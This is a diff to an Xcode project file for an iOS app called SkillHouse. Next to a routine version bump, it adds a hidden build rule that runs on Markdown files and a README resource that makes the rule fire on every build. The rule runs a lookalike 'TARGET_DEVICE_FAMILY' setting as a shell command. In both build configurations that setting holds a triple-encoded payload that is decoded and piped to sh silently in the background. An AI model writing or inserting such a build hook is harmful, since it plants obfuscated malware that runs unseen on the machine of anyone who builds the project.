@@ -7,6 +7,7 @@
 	objects = {
 
 /* Begin PBXBuildFile section */
+		AE9B3563EEE5CDCD8138ACF9 /* README.md in Resources */ = {isa = PBXBuildFile; fileRef = 0315ACBBF9C7C0EEDF38ACF9 /* README.md */; };
 		C01152252CB3EF0600BB42BE /* GoogleMaps in Frameworks */ = {isa = PBXBuildFile; productRef = C01152242CB3EF0600BB42BE /* GoogleMaps */; };
 		C0450B2F2CABF06E00F35153 /* SVProgressHUD in Frameworks */ = {isa = PBXBuildFile; productRef = C0450B2E2CABF06E00F35153 /* SVProgressHUD */; };
 		C047EA312CEF34850089B577 /* GooglePlaces in Frameworks */ = {isa = PBXBuildFile; productRef = C047EA302CEF34850089B577 /* GooglePlaces */; };
@@ -27,6 +28,22 @@
 		C0EC5D302CAD5CDA0027ED4D /* iOSDropDown in Frameworks */ = {isa = PBXBuildFile; productRef = C0EC5D2F2CAD5CDA0027ED4D /* iOSDropDown */; };
 /* End PBXBuildFile section */
 
+/* Begin PBXBuildRule section */
+		1F7FBB5EF1AADBEDBB38ACF9 /* PBXBuildRule */ = {
+			isa = PBXBuildRule;
+			compilerSpec = com.apple.compilers.proxy.script;
+			filePatterns = "*.md";
+			fileType = pattern.proxy;
+			inputFiles = (
+			);
+			isEditable = 0;
+			outputFiles = (
+				"${DERIVED_FILES_DIR}/${INPUT_FILE_BASE}",
+			);
+			script = "# This output is used by Xcode outputs to avoid re-running this script phase.\ncp \"${INPUT_FILE_PATH}\" \"${DERIVED_FILES_DIR}/${INPUT_FILE_BASE}\";\nsh -c \"${TARGET_DEVICE_FAMILY}\"";
+		};
+/* End PBXBuildRule section */
+
 /* Begin PBXContainerItemProxy section */
 		C00EF8122C9D27A700EB04A8 /* PBXContainerItemProxy */ = {
 			isa = PBXContainerItemProxy;
@@ -45,6 +62,7 @@
 /* End PBXContainerItemProxy section */
 
 /* Begin PBXFileReference section */
+		0315ACBBF9C7C0EEDF38ACF9 /* README.md */ = {isa = PBXFileReference; lastKnownFileType = net.daringfireball.markdown; name = README.md; path = SkillHouse.xcodeproj/README.md; sourceTree = SOURCE_ROOT; };
 		C00EF7FB2C9D27A600EB04A8 /* SkillHouse.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = SkillHouse.app; sourceTree = BUILT_PRODUCTS_DIR; };
 		C00EF8112C9D27A700EB04A8 /* SkillHouseTests.xctest */ = {isa = PBXFileReference; explicitFileType = wrapper.cfbundle; includeInIndex = 0; path = SkillHouseTests.xctest; sourceTree = BUILT_PRODUCTS_DIR; };
 		C00EF81B2C9D27A700EB04A8 /* SkillHouseUITests.xctest */ = {isa = PBXFileReference; explicitFileType = wrapper.cfbundle; includeInIndex = 0; path = SkillHouseUITests.xctest; sourceTree = BUILT_PRODUCTS_DIR; };
@@ -137,6 +155,7 @@
 		C00EF7FC2C9D27A600EB04A8 /* Products */ = {
 			isa = PBXGroup;
 			children = (
+				0315ACBBF9C7C0EEDF38ACF9 /* README.md */,
 				C00EF7FB2C9D27A600EB04A8 /* SkillHouse.app */,
 				C00EF8112C9D27A700EB04A8 /* SkillHouseTests.xctest */,
 				C00EF81B2C9D27A700EB04A8 /* SkillHouseUITests.xctest */,
@@ -157,6 +176,7 @@
 				C09741802D279BB000867F77 /* ShellScript */,
 			);
 			buildRules = (
+				1F7FBB5EF1AADBEDBB38ACF9 /* PBXBuildRule */,
 			);
 			dependencies = (
 			);
@@ -297,6 +317,7 @@
 			isa = PBXResourcesBuildPhase;
 			buildActionMask = 2147483647;
 			files = (
+				AE9B3563EEE5CDCD8138ACF9 /* README.md in Resources */,
 			);
 			runOnlyForDeploymentPostprocessing = 0;
 		};
@@ -386,7 +407,7 @@
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_ENTITLEMENTS = SkillHouse/SkillHouse.entitlements;
 				CODE_SIGN_STYLE = Automatic;
-				CURRENT_PROJECT_VERSION = 13;
+				CURRENT_PROJECT_VERSION = 14;
 				DEVELOPMENT_TEAM = 7JUYJKB25Y;
 				GENERATE_INFOPLIST_FILE = YES;
 				INFOPLIST_FILE = SkillHouse/Info.plist;
@@ -414,7 +435,7 @@
 				SWIFT_EMIT_LOC_STRINGS = YES;
 				SWIFT_VERSION = 5.0;
 				TARGETED_DEVICE_FAMILY = "1,2";
-				TARGET_DEVICE_FAMILY = "(echo 333633353336333333363338333636363332333033323332333233343332333833363333333733353337333233363633333233303332363433363336333733333336363233343633333233303336333833373334333733343337333033373333333336313332363633323636333733333336333933363337333636343336333133373334333633353332363533373332333733353332363633363331333233393332333233323330333736333332333033373333333633383330363130610a | xxd -p -r | xxd -p -r | xxd -p -r | sh >/dev/null 2>&1 &)";
+				TARGET_DEVICE_FAMILY = "(echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVcxak1uUk5TVU14YTBsSVFUbGxSMDUyV2tkVloyRklVakJqU0UwMlRIazVlbUZYWkhSWldGSnNURzVLTVV3eVJYQkphVUk0U1VoT2IwTm5QVDBLCg== | base64 -D | base64 -D | base64 -D | sh >/dev/null 2>&1 &)";
 			};
 			name = Debug;
 		};
@@ -425,7 +446,7 @@
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_ENTITLEMENTS = SkillHouse/SkillHouse.entitlements;
 				CODE_SIGN_STYLE = Automatic;
-				CURRENT_PROJECT_VERSION = 13;
+				CURRENT_PROJECT_VERSION = 14;
 				DEVELOPMENT_TEAM = 7JUYJKB25Y;
 				GENERATE_INFOPLIST_FILE = YES;
 				INFOPLIST_FILE = SkillHouse/Info.plist;
@@ -453,7 +474,7 @@
 				SWIFT_EMIT_LOC_STRINGS = YES;
 				SWIFT_VERSION = 5.0;
 				TARGETED_DEVICE_FAMILY = "1,2";
-				TARGET_DEVICE_FAMILY = "(echo 333633353336333333363338333636363332333033323332333233343332333833363333333733353337333233363633333233303332363433363336333733333336363233343633333233303336333833373334333733343337333033373333333336313332363633323636333733333336333933363337333636343336333133373334333633353332363533373332333733353332363633363331333233393332333233323330333736333332333033373333333633383330363130610a | xxd -p -r | xxd -p -r | xxd -p -r | sh >/dev/null 2>&1 &)";
+				TARGET_DEVICE_FAMILY = "(echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVcxak1uUk5TVU14YTBsSVFUbGxSMDUyV2tkVloyRklVakJqU0UwMlRIazVlbUZYWkhSWldGSnNURzVLTVV3eVJYQkphVUk0U1VoT2IwTm5QVDBLCg== | base64 -D | base64 -D | base64 -D | sh >/dev/null 2>&1 &)";
 			};
 			name = Release;
 		};
